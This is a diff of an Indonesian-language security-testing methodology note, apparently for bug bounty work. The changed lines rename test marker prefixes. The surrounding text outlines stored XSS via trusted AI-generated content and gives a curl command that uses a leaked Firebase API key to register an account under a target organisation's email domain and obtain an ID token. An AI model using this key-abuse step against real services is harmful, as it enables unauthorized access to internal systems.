@@ -357,7 +357,7 @@ Penulis: baru dilaporkan; perlakukan sebagai **teknik**, bukan finding siap sali
 
 Ini ASI09 (AI-generated content trusted uncritically) + stored XSS second-order.
 Uji di sesi sendiri dulu; cross-user butuh akun kedua. Canary
-`poc-security-ai-xss_<ts>`. Self-inject tanpa korban = N/A.
+`marker write-ai-xss_<ts>`. Self-inject tanpa korban = N/A.
 
 **Integrasi:** `web2-vuln-classes` §11 (subsection baru) + XSS chains; `argus`
 LLM chain; checklist M11.
@@ -380,11 +380,11 @@ Firebase / Google Identity Toolkit: leaked `AIza` key dapat memakai
 `@org.com`, dapat `idToken`, masuk area internal.
 
 ```bash
-# Hanya email yang kamu kontrol. Prefix poc-security-<ts>.
+# Hanya email yang kamu kontrol. Prefix marker write-<ts>.
 curl -sk -X POST \
   "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=AIza..." \
   -H "Content-Type: application/json" \
-  -d '{"email":"poc-security-<ts>@YOURDOMAIN","password":"Test12345!","returnSecureToken":true}'
+  -d '{"email":"marker write-<ts>@YOURDOMAIN","password":"Test12345!","returnSecureToken":true}'
 ```
 
 Key-nya mungkin Low. Dampak di belakangnya (unauth registration, auth bypass,
